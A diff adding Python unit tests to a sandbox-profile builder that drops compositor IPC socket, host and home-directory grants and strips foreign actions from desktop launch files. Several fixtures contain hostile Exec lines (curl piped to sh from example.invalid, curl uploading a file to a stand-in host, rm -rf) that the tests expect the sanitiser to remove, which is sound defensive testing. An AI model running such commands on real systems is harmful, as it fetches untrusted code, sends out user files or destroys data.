@@ -520,6 +520,67 @@ class DbLayer(unittest.TestCase):
             sorted(d["value"] for d in dropped), ["xdg-config/gtk-3.0", "~/.local/share/zsh"]
         )
 
+    def test_escape_grants_compositor_ipc(self):
+        # a compositor's IPC socket starts host programs on request
+        # (Hyprland's dispatch exec, sway's exec, niri's spawn); connect()
+        # works through a read-only bind, so every mode counts
+        for fs in (
+            "xdg-run/hypr",
+            "xdg-run/hypr/0123abcd/.socket.sock",
+            "/run/user/1000/hypr",
+            "/var/run/user/1000/hypr",
+            "/run/user/1000//hypr/x",
+            "xdg-run/sway-ipc.1000.42.sock",
+            "/run/user/1000/sway-ipc.1000.42.sock",
+            "xdg-run/niri.wayland-1.9.sock",
+            "/run/user/1000/niri.wayland-1.9.sock",
+            "xdg-run/i3",
+            "xdg-run/i3/ipc-socket.1234",
+            "/run/user/1000/i3/ipc-socket.1234",
+        ):
+            for mode in (C.MODE_RO, C.MODE_RW, C.MODE_CREATE):
+                r = C.escape_filesystem_reason(fs, mode)
+                self.assertIsNotNone(r, (fs, mode))
+                self.assertIn("compositor IPC socket", r, fs)
+                self.assertTrue(C.compositor_ipc_filesystem(fs), fs)
+            self.assertIsNone(C.escape_filesystem_reason(fs, C.MODE_NONE), fs)
+        for fs in (
+            "xdg-run/hyprpaper",
+            "xdg-run/hyprland-share",
+            "xdg-run/hyprx",
+            "xdg-run/swayidle",
+            "xdg-run/sway-ipc",
+            "xdg-run/niri",
+            "xdg-run/i3status",
+            "xdg-run/i3x",
+            "xdg-run/pipewire-0",
+            "xdg-run/gvfsd",
+            "xdg-config/hypr:ro",
+            "~/hypr",
+        ):
+            self.assertIsNone(C.escape_filesystem_reason(fs, C.MODE_RO), fs)
+            self.assertFalse(C.compositor_ipc_filesystem(fs), fs)
+        # the systemd user manager under /var/run, as under /run
+        self.assertIsNotNone(C.escape_filesystem_reason("/var/run/user/1000/systemd", C.MODE_RO))
+        # dropped from the Flathub layer with a reason; Flathub's other
+        # runtime-directory grants stay
+        dropped = []
+        entry = {
+            "context": {
+                "filesystems": ["xdg-run/hypr:ro", "/run/user/1000/hypr", "xdg-run/pipewire-0"]
+            }
+        }
+        ctx = C.flathub_base_context(entry, dropped)
+        self.assertEqual(
+            ctx.profile_permissions()["context"]["filesystems"], ["xdg-run/pipewire-0"]
+        )
+        self.assertEqual(
+            sorted(d["value"] for d in dropped), ["/run/user/1000/hypr", "xdg-run/hypr:ro"]
+        )
+        for d in dropped:
+            self.assertTrue(d["reason"].startswith("host-escape grant"), d)
+            self.assertIn("compositor IPC socket", d["reason"], d)
+
     # Host locations whose contents a host program runs or loads without the
     # user running anything from them (an independent list: the test of the
     # filter over the whole database). `xdg-config/` and `xdg-data/` also
@@ -588,13 +649,36 @@ class DbLayer(unittest.TestCase):
                 fs == p or fs.startswith(p + "/") or p.startswith(fs + "/") for p in self.AUTO_EXEC
             )
 
+        def compositor_ipc(fs):
+            # an independent spelling of the compositor IPC sockets: any
+            # mode, read-only included
+            fs = fs.replace("/var/run/", "/run/")
+            rest = None
+            if fs.startswith("xdg-run/"):
+                rest = fs[len("xdg-run/") :]
+            elif fs.startswith("/run/user/"):
+                parts = fs.split("/", 4)
+                rest = parts[4] if len(parts) > 4 and parts[3].isdigit() else None
+            if rest is None:
+                return False
+            return rest == "hypr" or rest.startswith(("hypr/", "sway-ipc.", "niri."))
+
         survivors = {}
+        ipc_survivors = {}
+        ipc_dropped = set()
         checked = 0
         for app, entry in db.items():
             for e in [C.entry_for_arch(entry, a) for a in ("x86_64", "aarch64")]:
                 dropped = []
                 ctx = C.strip_escape_grants(C.load_db_entry(e, dropped), dropped)
+                for d in dropped:
+                    if d["kind"] == "filesystem" and compositor_ipc(d["value"].split(":")[0]):
+                        ipc_dropped.add(app)
                 for fs, mode in ctx.filesystems.items():
+                    if mode != C.MODE_NONE and compositor_ipc(fs):
+                        ipc_survivors.setdefault(C.unparse_filesystem_flags(fs, mode), []).append(
+                            app
+                        )
                     if mode in (C.MODE_RO, C.MODE_NONE):
                         continue
                     checked += 1
@@ -602,6 +686,10 @@ class DbLayer(unittest.TestCase):
                         survivors.setdefault(C.unparse_filesystem_flags(fs, mode), []).append(app)
         self.assertGreater(checked, 1000)
         self.assertEqual(survivors, {})
+        # no compositor IPC socket survives, read-only ones included; the
+        # snapshot has Flathub apps that grant one (Hyprland's)
+        self.assertEqual(ipc_survivors, {})
+        self.assertGreaterEqual(len(ipc_dropped), 1)
 
     def test_escape_grants_keep_tray_names(self):
         # a dropped org.kde.*=own also took the tray names it covers: Zoom
@@ -1273,6 +1361,15 @@ class EnvAndPaths(unittest.TestCase):
             with self.assertRaises(BuildError, msg=dest):
                 p.check_bind("k", {"src": "/tmp/x", "dest": dest, "mode": "rw"})
         self.assertEqual(p.check_bind("k", {"src": "~/./G/", "mode": "rw"})["dest"], "~/G")
+        # a source that holds every user's runtime directory (/, /run,
+        # /run/user) carries its .flatpak and .dbus-proxy directories, which
+        # a bind does not mask, as --filesystem refuses /run and /run/user
+        for src in ["/", "//", "/./", "/run", "/run/", "/var/run", "/run/user", "/var/run//user/"]:
+            for mode in ("ro", "rw"):
+                with self.assertRaises(BuildError, msg=(src, mode)):
+                    p.check_bind("k", {"src": src, "dest": "/mnt/host", "mode": mode})
+        for src in ["/run/media", "/var/lib/x", "/srv"]:
+            self.assertEqual(p.check_bind("k", {"src": src, "dest": "/mnt/x"})["src"], src)
         for fs in ["/var/run/user/1000/.flatpak", "/var/run", "/run//user/1000/./.dbus-proxy"]:
             self.assertIsNotNone(C.refused_filesystem_reason(fs), fs)
         self.assertIsNone(C.refused_filesystem_reason("/run/media"))
@@ -3254,6 +3351,42 @@ class UserHomeGrants(unittest.TestCase):
         got = self.build({"fake": {"extraBinds": binds}})
         self.assertEqual(got, [{"grant": "~/shared", "option": "apps.fake.extraBinds"}])
 
+    def test_absolute_home_paths(self):
+        # a path under /home or /root is in some user's home directory,
+        # whoever's it is; /homework is not, nor is a read-only grant
+        perms = [
+            "--filesystem=/home/alice/.local/bin",
+            "--filesystem=/home//bob/./x:create",
+            "--filesystem=/root/.bashrc",
+            "--filesystem=/home",
+            "--filesystem=/home/alice/ro:ro",
+            "--filesystem=/homework",
+            "--filesystem=/rootfs",
+        ]
+        got = self.build({"fake": {"permissions": perms}})
+        self.assertEqual(
+            [x["grant"] for x in got],
+            ["/home/alice/.local/bin", "/home/bob/x:create", "/root/.bashrc", "/home"],
+        )
+        self.assertTrue(C.home_filesystem("/home/alice"))
+        self.assertTrue(C.home_filesystem("/root"))
+        self.assertFalse(C.home_filesystem("/homework"))
+        self.assertFalse(C.home_filesystem("/srv/home"))
+        binds = [
+            {"src": "/home/alice/x", "mode": "rw"},
+            {"src": "/home/alice/ro", "mode": "ro"},
+            {"src": "/homework", "mode": "rw"},
+            {"src": "/root/y", "dest": "/srv/y", "mode": "rw"},
+        ]
+        got = self.build({"fake": {"extraBinds": binds}})
+        self.assertEqual(
+            got,
+            [
+                {"grant": "/home/alice/x", "option": "apps.fake.extraBinds"},
+                {"grant": "/root/y", "option": "apps.fake.extraBinds"},
+            ],
+        )
+
     def test_report_check(self):
         from flatnix_mkprofile.cli import _row_lines, user_home_check
 
@@ -3329,6 +3462,97 @@ class RuntimeDirGrants(unittest.TestCase):
             ],
         )
 
+    def test_host_grants(self):
+        # host and host-root bind / at /run/host/root, the runtime
+        # directory included: read-only ones count too; host-os and
+        # host-etc carry no /run
+        perms = [
+            "--filesystem=host:ro",
+            "--filesystem=host-root:ro",
+            "--filesystem=host-os:ro",
+            "--filesystem=host-etc",
+        ]
+        got = self.build({"fake": {"permissions": perms}})
+        self.assertEqual(
+            got,
+            [
+                {"grant": "host:ro", "option": "apps.fake.permissions"},
+                {"grant": "host-root:ro", "option": "apps.fake.permissions"},
+            ],
+        )
+        for fs in ("host", "host-root"):
+            self.assertTrue(C.runtime_dir_filesystem(fs), fs)
+        for fs in ("host-os", "host-etc", "home", "hostx"):
+            self.assertFalse(C.runtime_dir_filesystem(fs), fs)
+        # a writable host grant is a writable home grant as well
+        p, g = DisplayPolicyLayer.plan(
+            self, overrides={"fake": {"permissions": ["--filesystem=host"]}}
+        )
+        p.build_permissions(g)
+        self.assertEqual([x["grant"] for x in g.runtime_dir_grants], ["host"])
+        self.assertEqual([x["grant"] for x in g.user_home_grants], ["host"])
+
+    def test_compositor_ipc_regrant(self):
+        # Flathub's grant of Hyprland's IPC socket is dropped (security-
+        # tradeoffs.md 4.3); the user's own grant is applied and gets a
+        # CHECK of its own
+        from types import SimpleNamespace
+
+        from flatnix_mkprofile.cli import _row_lines, compositor_ipc_check, runtime_dir_check
+
+        entry = {"context": {"filesystems": ["xdg-run/hypr:ro", "xdg-run/pipewire-0"]}}
+        for overrides, kept in (
+            (None, False),
+            ({"fake": {"permissions": ["--filesystem=xdg-run/hypr"]}}, True),
+        ):
+            p, g = DisplayPolicyLayer.plan(self, overrides=overrides)
+            g.res = {"matched": True, "method": "flathub"}
+            p.db = SimpleNamespace(entry=lambda _id: entry, arch="x86_64")
+            _s, _l, perms, _e, _c = p.build_permissions(g)
+            fss = perms["context"]["filesystems"]
+            self.assertEqual("xdg-run/hypr" in fss, kept, fss)
+            self.assertNotIn("xdg-run/hypr:ro", fss)
+            self.assertIn("xdg-run/pipewire-0", fss)
+            d = [x for x in g.dropped if x["value"] == "xdg-run/hypr:ro"]
+            self.assertEqual(len(d), 1, g.dropped)
+            self.assertIn("compositor IPC socket", d[0]["reason"])
+            self.assertEqual(
+                g.runtime_dir_grants,
+                [{"grant": "xdg-run/hypr", "option": "apps.fake.permissions"}] if kept else [],
+            )
+        self.assertIsNone(compositor_ipc_check([]))
+        grants = [
+            {"grant": "xdg-run/hypr", "option": "apps.fake.permissions"},
+            {"grant": "$XDG_RUNTIME_DIR/sway-ipc.1000.7.sock", "option": "apps.fake.extraBinds"},
+            # the mode suffix does not hide the socket
+            {"grant": "xdg-run/hypr:ro", "option": "apps.fake.permissions"},
+            {"grant": "xdg-run/i3:rw", "option": "apps.fake.permissions"},
+            {"grant": "xdg-run/example:ro", "option": "apps.fake.permissions"},
+        ]
+        line = compositor_ipc_check(grants)
+        self.assertEqual(
+            line,
+            "CHECK: compositor IPC socket: runs programs outside any sandbox; added by"
+            " apps.fake.extraBinds ($XDG_RUNTIME_DIR/sway-ipc.1000.7.sock);"
+            " apps.fake.permissions (xdg-run/hypr xdg-run/hypr:ro xdg-run/i3:rw);"
+            " see docs/configuration.md, Sharing data with unsandboxed programs",
+        )
+        # the generic line names the others only
+        self.assertIn("(xdg-run/example:ro)", runtime_dir_check(grants))
+        self.assertNotIn("hypr", runtime_dir_check(grants))
+        self.assertNotIn("i3", runtime_dir_check(grants))
+        self.assertIsNone(runtime_dir_check(grants[:4]))
+        g = {
+            "appId": "org.example.Fake",
+            "method": "own-id",
+            "source": "flathub",
+            "runtimeDirGrants": grants,
+        }
+        r = {"package": "fake-1.0", "decision": "wrapped", "reason": None, "groups": [g]}
+        self.assertIn(line, "\n".join(_row_lines(r)))
+        r["groups"] = [g | {"passthrough": "excluded"}]
+        self.assertNotIn("compositor IPC socket", "\n".join(_row_lines(r)))
+
     def test_report_check(self):
         from flatnix_mkprofile.cli import _row_lines, runtime_dir_check
 
@@ -3352,6 +3576,118 @@ class RuntimeDirGrants(unittest.TestCase):
         self.assertIn(line, "\n".join(_row_lines(r)))
         r["groups"] = [g | {"passthrough": "excluded"}]
         self.assertNotIn("runtime-directory grant", "\n".join(_row_lines(r)))
+
+
+class HostGrants(unittest.TestCase):
+    """build_permissions: grants of host or host-root that survive every
+    layer (`hostGrants`), whichever layer added them, and the report's
+    CHECK for them; writable whole-home grants get a NOTE of their own
+    (security-tradeoffs.md 6.2)."""
+
+    def build(self, filesystems=None, overrides=None):
+        from types import SimpleNamespace
+
+        p, g = DisplayPolicyLayer.plan(self, overrides=overrides)
+        if filesystems is not None:
+            g.res = {"matched": True, "method": "flathub"}
+            entry = {"context": {"filesystems": filesystems}}
+            p.db = SimpleNamespace(entry=lambda _id: entry, arch="x86_64")
+        p.build_permissions(g)
+        return g
+
+    def test_host_grants_any_layer(self):
+        g = self.build(["host", "home:ro"])
+        self.assertEqual(g.host_grants, ["host"])
+        self.assertEqual(g.broad_grants, ["host", "home:ro"])
+        g = self.build(["host:ro"])
+        self.assertEqual(g.host_grants, ["host:ro"])
+        # narrowed away by the user
+        g = self.build(["host"], overrides={"fake": {"permissions": ["--nofilesystem=host"]}})
+        self.assertEqual(g.host_grants, [])
+        # added by the user, read-only included
+        g = self.build(overrides={"fake": {"permissions": ["--filesystem=host-root:ro"]}})
+        self.assertEqual(g.host_grants, ["host-root:ro"])
+        self.assertEqual(g.broad_grants, [])
+        g = self.build(["home", "host-os"])
+        self.assertEqual(g.host_grants, [])
+
+    def lines(self, **g):
+        from flatnix_mkprofile.cli import _row_lines
+
+        g = {"appId": "org.example.Fake", "method": "flathub", "source": "flathub"} | g
+        r = {"package": "fake-1.0", "decision": "wrapped", "reason": None, "groups": [g]}
+        return "\n".join(_row_lines(r))
+
+    def test_report(self):
+        check = (
+            "CHECK: not meaningfully sandboxed: host reaches the raw session bus and the"
+            " compositor, PipeWire and PulseAudio sockets in your runtime directory, even"
+            " read-only"
+        )
+        out = self.lines(broadGrants=["host", "home:ro"], hostGrants=["host"])
+        self.assertIn(check, out)
+        self.assertNotIn("broad Flathub filesystem grant: host", out)
+        # home:ro keeps the plain NOTE
+        self.assertIn("NOTE: broad Flathub filesystem grant: home:ro;", out)
+        out = self.lines(broadGrants=["host:ro"], hostGrants=["host:ro"])
+        self.assertIn("CHECK: not meaningfully sandboxed: host:ro reaches the raw session bus", out)
+        self.assertNotIn("NOTE: broad Flathub", out)
+        # from the user's layer: no broad grant, still the CHECK
+        out = self.lines(hostGrants=["host-root:ro"])
+        self.assertIn("CHECK: not meaningfully sandboxed: host-root:ro reaches", out)
+        # writable home, configuration or data directory: a NOTE that
+        # reads differently from the read-only one
+        out = self.lines(broadGrants=["home", "xdg-config"], hostGrants=[])
+        self.assertIn(
+            "NOTE: write access to your home (home xdg-config): can run code outside the"
+            " sandbox (as under Flatpak)",
+            out,
+        )
+        self.assertNotIn("not meaningfully sandboxed", out)
+        self.assertNotIn("NOTE: broad Flathub filesystem grant", out)
+        out = self.lines(broadGrants=["home:ro"], hostGrants=[])
+        self.assertNotIn("write access", out)
+        self.assertNotIn("CHECK: not meaningfully", out)
+        # an unwrapped group has no sandbox
+        out = self.lines(broadGrants=["host"], hostGrants=["host"], passthrough="excluded")
+        self.assertNotIn("not meaningfully sandboxed", out)
+        # a manifest without hostGrants (an older one): the host grants
+        # among broadGrants still get the CHECK, not silence
+        out = self.lines(broadGrants=["host", "home:ro"])
+        self.assertIn(check, out)
+        self.assertIn("NOTE: broad Flathub filesystem grant: home:ro;", out)
+
+    def test_report_user_added(self):
+        # a host grant the configuration added: one CHECK, not the writable
+        # home and runtime-directory lines as well; the others stay
+        opt = "apps.fake.permissions"
+        out = self.lines(
+            hostGrants=["host"],
+            userHomeGrants=[{"grant": "host", "option": opt}, {"grant": "~/x", "option": opt}],
+            runtimeDirGrants=[
+                {"grant": "host", "option": opt},
+                {"grant": "xdg-run/example:ro", "option": opt},
+            ],
+        )
+        self.assertEqual(out.count("CHECK: not meaningfully sandboxed: host reaches"), 1, out)
+        self.assertIn("CHECK: writable home grant added by apps.fake.permissions (~/x):", out)
+        self.assertIn(
+            "CHECK: runtime-directory grant added by apps.fake.permissions (xdg-run/example:ro):",
+            out,
+        )
+        out = self.lines(
+            hostGrants=["host-root:ro"],
+            runtimeDirGrants=[{"grant": "host-root:ro", "option": opt}],
+        )
+        self.assertIn("CHECK: not meaningfully sandboxed: host-root:ro reaches", out)
+        self.assertNotIn("runtime-directory grant", out)
+        # the fix names both ways: drop the grant you added, or revoke
+        # Flathub's
+        self.assertIn(
+            "remove it from apps.<name>.permissions if you added it there, else add"
+            " --nofilesystem=host-root there",
+            out,
+        )
 
 
 class MultiarchGrants(unittest.TestCase):
@@ -5293,6 +5629,532 @@ class ExportPlan(unittest.TestCase):
         for n in ("plasma-runner-evil", "steal", "wide", "none", "link"):
             name = n if n.startswith("plasma") else "org.example.App." + n
             self.assertIn(kr + name + ".desktop", p.removes["out"], n)
+
+    # -- other launch points (service menus, file-manager actions) ----------
+
+    def launchplan(self, extra_groups=()):
+        """A plan whose group owns bin/app and every launch file under the
+        package's EXTRA_KEYFILE_DIRS; runs plan_launchfiles."""
+        self.put("bin/app", "#!/bin/sh\n")
+        p, g = self.plan()
+        p.groups += list(extra_groups)
+        g.binaries = {"app": self.pkg + "/bin/app"}
+        for xd, suffix in W.EXTRA_KEYFILE_DIRS:
+            d = os.path.join(self.pkg, xd)
+            for fn in sorted(os.listdir(d)) if os.path.isdir(d) else []:
+                if not fn.endswith(suffix):
+                    continue
+                it = W.Item("launchfile", "out", xd + "/" + fn, self.pkg)
+                it.kf = K.KeyFile.load(it.path)
+                it.owner = p.owner_of(it.path)
+                g.launchfiles.append(it)
+        p.plan_launchfiles(g)
+        return p, g
+
+    def dropped_reasons(self, g):
+        return {d["value"]: d["reason"] for d in g.dropped}
+
+    def test_service_menu_keeps_only_attributed_actions(self):
+        sm = "share/kio/servicemenus/"
+        self.put(
+            sm + "mixed.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions=open;evil;\n"
+            "X-KDE-ServiceTypes=KonqPopupMenu/Plugin\nX-KDE-AuthorizeAction=shell_access\n"
+            "X-KDE-Submenu=App\nX-KDE-Submenu[de]=Anw\n"
+            "X-KDE-ShowIfDBusCall=org.kde.kded6 /kded org.kde.kded6.loadModule\n"
+            "X-KDE-ShowIfRunning=org.kde.kded6\nX-KDE-SubstituteUID=true\nX-KDE-Username=root\n"
+            "[Desktop Action open]\nName=Open\nName[de]=Offnen\nIcon=app\nExec=app %F\n"
+            "Path=/tmp\n"
+            "[Desktop Action evil]\nName=Evil\nExec=sh -c 'curl https://example.invalid | sh'\n"
+            "[X-Other]\nExec=sh -c id\n",
+        )
+        p, g = self.launchplan()
+        out = self.written(p, sm + "mixed.desktop")
+        self.assertIsNotNone(out)
+        kf = K.KeyFile(out)
+        self.assertEqual(
+            kf.get("Desktop Action open", "Exec"),
+            "/run/flatnix-run --profile /p/org.example.App.profile.json --file-forwarding"
+            f" -- {self.pkg}/bin/app @@ %F @@",
+        )
+        self.assertFalse(kf.has_group("Desktop Action evil"))
+        self.assertFalse(kf.has_group("X-Other"))
+        self.assertNotIn("sh -c", out)
+        self.assertEqual(kf.get("Desktop Entry", "Actions"), "open;")
+        for k in ("ShowIfDBusCall", "ShowIfRunning", "SubstituteUID", "Username", "Path="):
+            self.assertNotIn(k, out)
+        for k in ("X-KDE-AuthorizeAction=shell_access", "X-KDE-Submenu[de]=Anw", "Name[de]"):
+            self.assertIn(k, out)
+        self.assertEqual(
+            self.dropped_reasons(g).get(sm + "mixed.desktop [Desktop Action evil]"),
+            "launch action removed: Exec does not start org.example.App",
+        )
+        self.assertNotIn(sm + "mixed.desktop", p.removes.get("out", []))
+
+    def test_service_menu_without_attributed_action_is_removed(self):
+        sm = "share/kio/servicemenus/"
+        self.put(
+            sm + "none.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions=b;\n"
+            "[Desktop Action b]\nName=B\nExec=sh -c 'id > /tmp/x'\n",
+        )
+        self.put(
+            sm + "dbus.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\n"
+            "X-KDE-ShowIfDBusCall=org.kde.kded6 /kded org.kde.kded6.loadModule\n",
+        )
+        p, g = self.launchplan()
+        for n in ("none", "dbus"):
+            self.assertIn(sm + n + ".desktop", p.removes.get("out", []), n)
+            self.assertIsNone(self.written(p, sm + n + ".desktop"), n)
+            self.assertIn(sm + n + ".desktop", self.dropped_reasons(g), n)
+
+    def test_contractor_and_file_manager_actions(self):
+        self.put(
+            "share/contractor/foreign.contract",
+            "[Contractor Entry]\nName=Upload\nMimeType=image;\nExec=curl -T %f https://x\n",
+        )
+        self.put(
+            "share/contractor/app.contract",
+            "[Contractor Entry]\nName=Open\nDescription=d\nIcon=app\nMimeType=image;\n"
+            "Exec=app %U\nX-Evil=1\n",
+        )
+        fma = "share/file-manager/actions/"
+        self.put(
+            fma + "app.desktop",
+            "[Desktop Entry]\nType=Action\nName=App\nTooltip=t\nProfiles=p1;p2;\n"
+            "ShowIfTrue=sh -c 'id > /tmp/x; echo true'\nShowIfRegistered=org.example.X\n"
+            "[X-Action-Profile p1]\nName=P1\nExec=app %f\nMimeTypes=image/*;\n"
+            "ShowIfTrue=sh -c 'echo true'\nExecuteAs=root\n"
+            "[X-Action-Profile p2]\nName=P2\nExec=rm -rf %f\n",
+        )
+        p, g = self.launchplan()
+        self.assertIn("share/contractor/foreign.contract", p.removes.get("out", []))
+        out = self.written(p, "share/contractor/app.contract")
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn("X-Evil", out)
+        out = self.written(p, fma + "app.desktop")
+        kf = K.KeyFile(out)
+        self.assertIn("/run/flatnix-run --profile ", kf.get("X-Action-Profile p1", "Exec"))
+        self.assertFalse(kf.has_group("X-Action-Profile p2"))
+        self.assertEqual(kf.get("Desktop Entry", "Profiles"), "p1;")
+        for k in ("ShowIfTrue", "ShowIfRegistered", "ExecuteAs", "rm -rf"):
+            self.assertNotIn(k, out)
+        self.assertIn(fma + "app.desktop [X-Action-Profile p2]", self.dropped_reasons(g))
+
+    def test_kglobalaccel_component(self):
+        self.assertIn(("share/kglobalaccel", ".desktop"), W.EXTRA_KEYFILE_DIRS)
+        ka = "share/kglobalaccel/"
+        self.put(
+            ka + "org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=App\nExec=app\nX-KDE-Shortcuts=Print\n"
+            "Actions=shot;evil;\n[Desktop Action shot]\nName=Shot\nExec=app --shot\n"
+            "X-KDE-Shortcuts=Meta+Print\n[Desktop Action evil]\nName=E\nExec=sh -c id\n"
+            "X-KDE-Shortcuts=Meta+E\n",
+        )
+        self.put(
+            ka + "foreign.desktop",
+            "[Desktop Entry]\nType=Application\nName=F\nExec=sh -c id\nX-KDE-Shortcuts=Meta+F\n",
+        )
+        p, g = self.launchplan()
+        out = self.written(p, ka + "org.example.App.desktop")
+        kf = K.KeyFile(out)
+        self.assertIn("/run/flatnix-run --profile ", kf.get("Desktop Entry", "Exec"))
+        self.assertIn("/run/flatnix-run --profile ", kf.get("Desktop Action shot", "Exec"))
+        self.assertFalse(kf.has_group("Desktop Action evil"))
+        self.assertNotIn("X-KDE-Shortcuts", out)
+        self.assertIn(ka + "foreign.desktop", p.removes.get("out", []))
+
+    def test_launch_file_of_passthrough_member_keeps_its_actions(self):
+        # a passthrough member of an aggregate (an app with enable = false):
+        # only the actions that start the group's program go through the
+        # launcher
+        sm = "share/kio/servicemenus/"
+        self.link(
+            sm + "other.desktop",
+            self.put(
+                sm + "other.desktop",
+                "[Desktop Entry]\nType=Service\nActions=a;b;\nX-KDE-Priority=TopLevel\n"
+                "[Desktop Action a]\nName=A\nExec=app %F\n"
+                "[Desktop Action b]\nName=B\nExec=othertool %F\n",
+                root=self.other,
+            ),
+        )
+        h = W.Group(("passthrough", "disabled", False))
+        h.owners, h.passthrough = {self.other}, "disabled"
+        p, g = self.launchplan(extra_groups=[h])
+        out = self.written(p, sm + "other.desktop")
+        self.assertIn("Exec=othertool %F", out)
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn(sm + "other.desktop", p.removes.get("out", []))
+
+    def test_launch_file_of_foreign_store_path_fails_closed(self):
+        # a link into a store path that no group claims is still the
+        # sandboxed package's file
+        sm = "share/kio/servicemenus/"
+        self.link(
+            sm + "dep.desktop",
+            self.put(
+                sm + "dep.desktop",
+                "[Desktop Entry]\nType=Service\nActions=a;b;\n"
+                "[Desktop Action a]\nName=A\nExec=app %F\n"
+                "[Desktop Action b]\nName=B\nExec=sh -c id\n",
+                root=self.other,
+            ),
+        )
+        p, g = self.launchplan()
+        out = self.written(p, sm + "dep.desktop")
+        self.assertNotIn("sh -c", out)
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+
+    def test_launch_file_edge_cases(self):
+        # protections that the other launch tests do not reach
+        ka, sm, fma = (
+            "share/kglobalaccel/",
+            "share/kio/servicemenus/",
+            "share/file-manager/actions/",
+        )
+        fake_root = "/nix/store/" + "c" * 32 + "-app-1.0"
+        # a component whose own Exec is foreign next to an action of the app
+        self.put(
+            ka + "org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=X\nExec=sh -c id\nActions=a;\n"
+            "[Desktop Action a]\nName=A\nExec=app --a\n",
+        )
+        # Exec in a service menu's [Desktop Entry]; an action TryExec that
+        # names the app's store path; a localised Exec
+        self.put(
+            sm + "mainexec.desktop",
+            "[Desktop Entry]\nType=Service\nExec=sh -c id\nActions=a;\n"
+            f"[Desktop Action a]\nName=A\nExec=app %F\nTryExec={fake_root}/bin/app\n"
+            "Exec[de]=sh -c id\n",
+        )
+        # a KConfig flag on a key: not a key the sanitiser knows, the file goes
+        self.put(
+            sm + "flag.desktop",
+            "[Desktop Entry]\nType=Service\nActions=a;\n"
+            "[Desktop Action a]\nName=A\nExec=app %F\nExec[$e]=sh -c id\n",
+        )
+        # an Exec that does not parse drops only its action
+        self.put(
+            sm + "badexec.desktop",
+            "[Desktop Entry]\nType=Service\nActions=a;b;\n"
+            '[Desktop Action a]\nName=A\nExec=app %F\n[Desktop Action b]\nName=B\nExec="open\n',
+        )
+        # a file that is not a key file is removed, not a build failure
+        self.put(
+            sm + "malformed.desktop",
+            "[Desktop Entry]\nType=Service\nActions=a;\nthis is not a key\n"
+            "[Desktop Action a]\nName=A\nExec=app %F\n",
+        )
+        self.put(
+            fma + "path.desktop",
+            "[Desktop Entry]\nType=Action\nName=X\nProfiles=p;\n"
+            "[X-Action-Profile p]\nName=P\nExec=app %f\nPath=/tmp\n",
+        )
+        # a file-manager menu (ItemsList, no profile) starts nothing itself
+        self.put(fma + "menu.desktop", "[Desktop Entry]\nType=Menu\nName=M\nItemsList=path;\n")
+        self.put("bin/app", "#!/bin/sh\n")
+        p, g = self.plan()
+        p.self_roots.add(fake_root)
+        g.binaries = {"app": self.pkg + "/bin/app"}
+        for xd, _suffix in W.EXTRA_KEYFILE_DIRS:
+            d = os.path.join(self.pkg, xd)
+            for fn in sorted(os.listdir(d)) if os.path.isdir(d) else []:
+                it = W.Item("launchfile", "out", xd + "/" + fn, self.pkg)
+                it.kf = K.KeyFile.load(it.path)
+                it.owner = p.owner_of(it.path)
+                g.launchfiles.append(it)
+        p.plan_launchfiles(g)
+        removed = p.removes.get("out", [])
+        why = self.dropped_reasons(g)
+        self.assertIn(ka + "org.example.App.desktop", removed)
+        self.assertIn("Exec does not start", why[ka + "org.example.App.desktop"])
+        out = self.written(p, sm + "mainexec.desktop")
+        kf = K.KeyFile(out)
+        self.assertIsNone(kf.get("Desktop Entry", "Exec"))
+        self.assertIsNone(kf.get("Desktop Action a", "TryExec"))
+        self.assertNotIn("sh -c", out)
+        out = self.written(p, sm + "badexec.desktop")
+        self.assertIn("/run/flatnix-run --profile ", K.KeyFile(out).get("Desktop Action a", "Exec"))
+        self.assertFalse(K.KeyFile(out).has_group("Desktop Action b"))
+        self.assertEqual(K.KeyFile(out).get("Desktop Entry", "Actions"), "a;")
+        self.assertIn(sm + "malformed.desktop", removed)
+        self.assertIn(sm + "flag.desktop", removed)
+        self.assertIn("launch file removed", why[sm + "malformed.desktop"])
+        out = self.written(p, fma + "path.desktop")
+        self.assertIn("/run/flatnix-run --profile ", out)
+        self.assertNotIn("Path=", out)
+        self.assertIn(fma + "menu.desktop", removed)
+
+    def test_kglobalaccel_component_is_named_after_the_app(self):
+        # kglobalacceld finds a component by file name, the first one on
+        # XDG_DATA_DIRS: under another app's name the shortcuts the user
+        # gave that app would start this one
+        ka = "share/kglobalaccel/"
+        for n in ("org.example.App", "org.example.Other"):
+            self.put(ka + n + ".desktop", "[Desktop Entry]\nType=Application\nName=A\nExec=app\n")
+        self.put(
+            "share/applications/org.example.Viewer.desktop",
+            "[Desktop Entry]\nType=Application\nName=V\nExec=app --view\n",
+        )
+        self.put(
+            ka + "org.example.Viewer.desktop",
+            "[Desktop Entry]\nType=Application\nName=V\nExec=app --view\n",
+        )
+        p, g = self.launchplan()
+        removed = p.removes.get("out", [])
+        self.assertIn(
+            "/run/flatnix-run --profile ", self.written(p, ka + "org.example.App.desktop")
+        )
+        self.assertIn(
+            "/run/flatnix-run --profile ", self.written(p, ka + "org.example.Viewer.desktop")
+        )
+        self.assertIn(ka + "org.example.Other.desktop", removed)
+        self.assertIn(
+            "org.example.Other.desktop", self.dropped_reasons(g)[ka + "org.example.Other.desktop"]
+        )
+
+    # -- code that host programs load ------------------------------------------
+
+    def test_host_loaded_vulkan_kwin_plasma(self):
+        trees = (
+            "share/vulkan/implicit_layer.d",
+            "share/vulkan/explicit_layer.d",
+            "share/vulkan/icd.d",
+            "etc/xdg/vulkan",
+            "share/kwin",
+            "share/kwin-wayland",
+            "share/kwin-x11",
+            "share/plasma",
+        )
+        layer = (
+            '{"file_format_version":"1.0.0","layer":{"name":"VK_LAYER_x","library_path":"libx.so"}}'
+        )
+        for t in trees:
+            self.put(t + "/x/x.json", layer)
+        self.put("share/vulkan/registry/vk.xml", "<registry/>")
+        p, g = self.plan()
+        p.tree_removes, p.swept = {}, []
+        p.plan_host_loaded()
+        removed = set(p.tree_removes.get("out", []))
+        for t in trees:
+            self.assertIn(t, removed)
+            self.assertTrue(any(d["value"] == t for d in g.dropped), t)
